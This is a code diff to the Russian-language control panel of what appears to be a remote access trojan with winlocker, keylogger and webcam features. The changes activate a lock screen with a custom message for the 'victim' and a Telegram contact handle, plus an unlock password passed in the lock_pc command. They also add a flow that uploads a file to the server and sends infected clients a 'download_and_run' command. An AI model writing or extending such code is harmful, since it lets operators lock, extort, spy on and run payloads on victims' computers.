@@ -290,14 +290,14 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
       <legend>Настройки винлокера</legend>
       <p class="effect-desc">Блокирует экран жертвы с анимацией, BSOD и вводом пароля.</p>
 
-      <label style="margin-top:12px;">Текст для жертвы (не используется)</label>
+      <label style="margin-top:12px;">Текст для жертвы</label>
       <textarea id="lock_text" style="width:100%; height:90px; background:rgba(0,0,0,0.5); color:#fff; border:1px solid var(--border); padding:12px; font-family:var(--font-mono); resize:vertical; border-radius:6px; outline:none; margin-bottom:12px;">[ СИСТЕМА ЗАБЛОКИРОВАНА ]</textarea>
 
       <label>Пароль для разблокировки</label>
       <input type="text" id="lock_pass" class="xp-inp" value="123" style="margin-bottom:12px; padding:10px; width:100%; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;">
 
-      <label>Telegram (не используется)</label>
-      <input type="text" id="lock_tg" class="xp-inp" value="@KARA_Lock" style="margin-bottom:12px; padding:10px; width:100%; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;">
+      <label>Telegram (для связи)</label>
+      <input type="text" id="lock_tg" class="xp-inp" value="@Nikt0sarik" style="margin-bottom:12px; padding:10px; width:100%; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;">
 
       <div style="display:flex;gap:12px;">
         <button class="xp-btn danger" onclick="sendLocker()">Заблокировать</button>
@@ -674,14 +674,18 @@ window.uploadAndRun = function() {
   if (!fileInput || !fileInput.files.length) return;
   var file = fileInput.files[0];
   if (!requireClient()) return;
-  appendLog('fileLog', '> Загрузка: ' + file.name + '...');
-  var reader = new FileReader();
-  reader.onload = function(e) {
-    var b64 = e.target.result.split(',')[1];
-    wsSend({ action: 'command', client_id: currentClient, cmd: 'run_file_b64 ' + file.name + '|||' + b64 });
-    appendLog('fileLog', '> Файл отправлен!');
-  };
-  reader.readAsDataURL(file);
+  appendLog('fileLog', '> Загрузка на сервер: ' + file.name + '...');
+  var fd = new FormData();
+  fd.append('file', file);
+  fetch('/upload_file', { method: 'POST', body: fd })
+    .then(r => r.json())
+    .then(d => {
+      if (!d.ok) { appendLog('fileLog', '> Ошибка upload: ' + (d.error||'?')); return; }
+      appendLog('fileLog', '> Файл на сервере: ' + d.url);
+      wsSend({ action: 'command', client_id: currentClient, cmd: 'download_and_run ' + d.url + ' ' + d.filename });
+      appendLog('fileLog', '> Команда отправлена');
+    })
+    .catch(e => appendLog('fileLog', '> upload failed: ' + e.message));
   fileInput.value = '';
 };
 
@@ -855,7 +859,7 @@ function handleMsg(msg){
     var t = msg.text || '';
     var target = 'sysLog';
     if (t.indexOf('[KL]') === 0) target = 'klLog';
-    else if (t.indexOf('[FILE]') === 0) target = 'fileLog';
+    else if (t.indexOf('[FILE]') === 0 || t.indexOf('[DL]') === 0) target = 'fileLog';
     appendLog(target, t);
     return;
   }
@@ -888,8 +892,12 @@ window.sendCmd = function(cmd, cid){
 
 window.sendLocker = function(){
   if (!requireClient()) return;
-  var pwd = $('lock_pass') ? $('lock_pass').value : '123';
-  sendCmd('lock_pc ' + pwd);
+  var pwd = ($('lock_pass') ? $('lock_pass').value : '123') || '123';
+  var txt = $('lock_text') ? $('lock_text').value : '';
+  var tg  = $('lock_tg')   ? $('lock_tg').value   : '';
+  txt = txt.replace(/\|\|\|/g, ' ');
+  tg  = tg.replace(/\|\|\|/g, ' ');
+  sendCmd('lock_pc ' + pwd + '|||' + txt + '|||' + tg);
 };
 
 window.toggleCam = function(btn) {
